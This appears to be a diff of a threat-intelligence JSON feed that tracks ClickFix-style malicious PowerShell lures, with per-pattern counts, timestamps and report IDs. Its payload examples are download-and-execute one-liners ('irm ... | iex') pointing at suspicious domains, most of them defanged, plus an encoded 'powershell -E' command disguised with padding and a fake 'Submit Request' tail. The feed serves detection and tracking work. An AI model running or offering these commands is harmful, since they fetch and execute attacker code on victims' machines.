@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 51,
-    "ReportCount": 51,
-    "FirstSeen": "2026-12-11T01:22:56.633000+00:00",
+    "DistinctPayloadCount": 50,
+    "ReportCount": 50,
+    "FirstSeen": "2026-12-11T13:26:39.878000+00:00",
     "LastSeen": "2026-12-17T09:52:24.609000+00:00",
     "ReportIds": [
-      "cmxiaxhkq03h90omllj4bthff",
       "cmxj0s72n05pz0omlynjam8gy",
       "cmxj2j63305sq0omlor386fob",
       "cmxjdsy7h05wg0omlh1n8rv29",
@@ -108,8 +107,7 @@
       "irm 'cloflare-codes.beer/46ec41911a16200f'|iex;",
       "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
       "irm 'cloflare-codes.beer/ca3753ea7dd05787'|iex;",
-      "irm 'cloflare-codes.beer/eab7e6ee690ac634'|iex;",
-      "irm 'cloflare-codes.beer/ee986a02f378b4ff'|iex;"
+      "irm 'cloflare-codes.beer/eab7e6ee690ac634'|iex;"
     ]
   },
   {
@@ -246,22 +244,22 @@
     ]
   },
   {
-    "Pattern": "irm <URL>|iex",
+    "Pattern": "irm '<URL>' | iex;",
     "DistinctPayloadCount": 4,
     "ReportCount": 4,
-    "FirstSeen": "2026-12-11T01:23:20.917000+00:00",
-    "LastSeen": "2026-12-14T17:42:12.562000+00:00",
+    "FirstSeen": "2026-12-17T23:32:11.936000+00:00",
+    "LastSeen": "2026-12-18T01:02:18.652000+00:00",
     "ReportIds": [
-      "cmxiay07c03ic0omlfv3mbl2i",
-      "cmximo5cb050b0oml6cj0dkv8",
-      "cmxinnika05cs0omlit482glc",
-      "cmxnk8duc12340omlq9gvxtw7"
+      "cmxs7211x05lx0omle1hssyjv",
+      "cmxs8h1oh05my0omlwqnr0l6f",
+      "cmxs8he5x05nt0oml2lhm2bg4",
+      "cmxsa9wxt05pw0omlcydqc5mb"
     ],
     "PayloadExamples": [
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=7e85|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a2f3|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d121|iex",
-      "irm https://sslyytocx22[.]cc/cdn/sync/traffic?r=6406|iex"
+      "irm 'https://prediyama[.]icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a' | iex;",
+      "irm 'https://prediyama[.]icu/buEQw25Ig7Blksvw=0e70485b1828d5aa' | iex;",
+      "irm 'https://prediyama[.]icu/o-r3Ob5c-is157_u=49e7b675a16ea811' | iex;",
+      "irm 'https://prediyama[.]icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0' | iex;"
     ]
   },
   {
@@ -282,20 +280,20 @@
     ]
   },
   {
-    "Pattern": "irm '<URL>' | iex;",
+    "Pattern": "irm <URL>|iex",
     "DistinctPayloadCount": 3,
     "ReportCount": 3,
-    "FirstSeen": "2026-12-17T23:32:11.936000+00:00",
-    "LastSeen": "2026-12-18T00:12:08.364000+00:00",
+    "FirstSeen": "2026-12-11T06:51:36.412000+00:00",
+    "LastSeen": "2026-12-14T17:42:12.562000+00:00",
     "ReportIds": [
-      "cmxs7211x05lx0omle1hssyjv",
-      "cmxs8h1oh05my0omlwqnr0l6f",
-      "cmxs8he5x05nt0oml2lhm2bg4"
+      "cmximo5cb050b0oml6cj0dkv8",
+      "cmxinnika05cs0omlit482glc",
+      "cmxnk8duc12340omlq9gvxtw7"
     ],
     "PayloadExamples": [
-      "irm 'https://prediyama[.]icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a' | iex;",
-      "irm 'https://prediyama[.]icu/o-r3Ob5c-is157_u=49e7b675a16ea811' | iex;",
-      "irm 'https://prediyama[.]icu/ofnTgyTO7dVRQL4i=72d216872c5d15a0' | iex;"
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a2f3|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d121|iex",
+      "irm https://sslyytocx22[.]cc/cdn/sync/traffic?r=6406|iex"
     ]
   },
   {
@@ -523,9 +521,9 @@
   {
     "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
     "DistinctPayloadCount": 1,
-    "ReportCount": 11,
+    "ReportCount": 12,
     "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
-    "LastSeen": "2026-12-17T07:12:28.349000+00:00",
+    "LastSeen": "2026-12-18T01:16:07.376000+00:00",
     "ReportIds": [
       "cmxntlacc13iy0omlcqxlfkvk",
       "cmxo26n9b15ah0omlmbma8jo7",
@@ -537,7 +535,8 @@
       "cmxpsrmgl010w0omli7ev98cp",
       "cmxqgwyd602js0omltmtdm4sg",
       "cmxqy40ca02xx0omluik8ddwt",
-      "cmxr823d003l10omlkohykuke"
+      "cmxr823d003l10omlkohykuke",
+      "cmxsarocv05qu0omlsmd4hnuq"
     ],
     "PayloadExamples": [
       "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
